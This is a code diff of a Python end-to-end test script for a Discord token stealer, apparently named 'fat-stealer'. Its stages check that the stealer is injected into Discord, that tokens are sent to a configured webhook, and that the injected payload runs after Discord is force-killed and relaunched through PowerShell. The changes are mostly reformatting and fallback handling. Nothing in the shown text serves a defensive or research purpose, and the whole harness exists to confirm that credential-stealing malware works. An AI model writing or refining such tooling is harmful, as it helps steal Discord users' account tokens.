@@ -71,8 +71,7 @@ def stage_steal() -> int:
     if not responses or min(responses) >= 300:
         return _fail("steal", f"webhook responses: {responses or 'none'}")
 
-    print(f"[OK] steal: webhook answered {responses}, "
-          f"tokens={results['counts']['tokens']}")
+    print(f"[OK] steal: webhook answered {responses}, tokens={results['counts']['tokens']}")
     return 0
 
 
@@ -80,12 +79,15 @@ def _launch_discord() -> bool:
     """Start Discord outside the SSH session tree so it survives."""
     command = (
         "Invoke-CimMethod -ClassName Win32_Process -MethodName Create "
-        "-Arguments @{CommandLine='\"%s\"'} | Select-Object -ExpandProperty ReturnValue"
-        % _discord_exe()
+        '-Arguments @{CommandLine="' + _discord_exe() + '"} '
+        "| Select-Object -ExpandProperty ReturnValue"
     )
     result = subprocess.run(
         ["powershell", "-NoProfile", "-Command", command],
-        capture_output=True, text=True, timeout=30,
+        capture_output=True,
+        text=True,
+        timeout=30,
+        check=False,
     )
     return result.stdout.strip() == "0"
 
@@ -93,23 +95,31 @@ def _launch_discord() -> bool:
 def _discord_exe() -> str:
     local = os.getenv("LOCALAPPDATA", "")
     discord_dir = os.path.join(local, "Discord")
+    fallback = os.path.join(discord_dir, "Discord.exe")
     try:
         versions = sorted(
-            (os.path.join(discord_dir, name)
-             for name in os.listdir(discord_dir) if name.startswith("app-")),
+            (
+                os.path.join(discord_dir, name)
+                for name in os.listdir(discord_dir)
+                if name.startswith("app-")
+            ),
             key=lambda p: tuple(int(x) for x in p.rsplit("app-", 1)[1].split(".")),
         )
-        return os.path.join(versions[-1], "Discord.exe")
-    except OSError:
-        return os.path.join(discord_dir, "Discord.exe")
+    except (OSError, ValueError):
+        return fallback
+    return os.path.join(versions[-1], "Discord.exe") if versions else fallback
 
 
 def stage_payload_runs() -> int:
     """Relaunch Discord and verify the injected payload executes."""
     marker = Path(os.getenv("TEMP", "")) / "fat-stealer-toplevel.txt"
 
-    subprocess.run(["taskkill", "/im", "Discord.exe", "/f"],
-                   capture_output=True, timeout=30)
+    subprocess.run(
+        ["taskkill", "/im", "Discord.exe", "/f"],
+        capture_output=True,
+        timeout=30,
+        check=False,
+    )
     marker.unlink(missing_ok=True)
 
     if not _launch_discord():
@@ -137,12 +147,8 @@ def main() -> int:
         print("[SKIP] set a real webhook_url in config.json to run the e2e")
         return 2
 
-    stages = [
-        ("inject", stage_inject),
-        ("steal", stage_steal),
-        ("payload", stage_payload_runs),
-    ]
-    for name, stage in stages:
+    stages = [stage_inject, stage_steal, stage_payload_runs]
+    for stage in stages:
         code = stage()
         if code != 0:
             return code
